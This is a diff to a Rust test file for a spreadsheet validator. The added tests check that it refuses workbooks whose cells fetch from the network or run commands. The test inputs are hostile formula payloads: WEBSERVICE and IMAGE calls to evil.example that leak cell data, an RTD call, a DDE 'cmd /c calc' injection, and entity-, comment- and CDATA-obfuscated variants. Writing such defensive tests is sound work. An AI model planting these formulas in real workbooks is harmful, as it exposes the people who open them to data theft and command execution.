@@ -518,6 +518,66 @@ fn a_workbook_that_is_more_than_numbers_is_refused() {
         check("t", &own(), BOOK, &workbook(&[(name, &text)]), piece);
     }
     check("t", &own(), BOOK, b"no archive", "cannot be read");
+    // Another kind of relationship does not lead past the check.
+    for kind in [
+        "http://example.com/whatever".to_owned(),
+        format!("{REL}/image"),
+        format!("{REL}/package "),
+    ] {
+        let link =
+            format!(r#"<Relationship Id="rId1" Type="{kind}" Target="../embeddings/book.xlsx"/>"#);
+        check("t", &link, BOOK, &plain, "other than a workbook of its own");
+    }
+    // Cells that fetch something, however they are written.
+    for formula in [
+        r#"WEBSERVICE("http://evil.example/?"&amp;A2)"#,
+        r#"1+_xlfn.IMAGE("http://evil.example/x")"#,
+        r#"RTD("prog.id","evil","x")"#,
+        "&#87;EBSERVICE (A1)",
+        "WEB<!-- x -->SERVICE(A1)",
+        "<![CDATA[WEBSERVICE(A1)]]>",
+        "cmd|' /c calc'!A0",
+    ] {
+        for (name, text) in [
+            (
+                "xl/worksheets/sheet1.xml",
+                format!("<x:worksheet><x:c><x:f>{formula}</x:f></x:c></x:worksheet>"),
+            ),
+            (
+                "xl/workbook.xml",
+                format!("<workbook><definedName name=\"a\">{formula}</definedName></workbook>"),
+            ),
+        ] {
+            check(
+                "t",
+                &own(),
+                BOOK,
+                &workbook(&[(name, &text)]),
+                "calculates with",
+            );
+        }
+    }
+    let panes = rels("webextensiontaskpanes", "t.xml", "");
+    check(
+        "t",
+        &own(),
+        BOOK,
+        &workbook(&[("_rels/.rels", &panes)]),
+        "does not know",
+    );
+    // What works with the numbers alone is fine, and so is text that
+    // looks like a formula.
+    let fine = workbook(&[
+        (
+            "xl/worksheets/sheet1.xml",
+            r#"<worksheet><c><f t="shared">SUM( A1:B2 )+_xlfn.IFS(A1&gt;1,"WEBSERVICE(x)")*'a|b'!A1</f></c><c><is><t>WEBSERVICE(A1)</t></is></c></worksheet>"#,
+        ),
+        (
+            "xl/sharedStrings.xml",
+            "<sst><si><t>see IMAGE (left)</t></si></sst>",
+        ),
+    ]);
+    change(with_chart("t", &own(), BOOK, &fine)).unwrap_or_else(|e| panic!("{e:?}"));
     // A placeholder that stays would be seen by a reader.
     check(
         "Sales {{year}}",
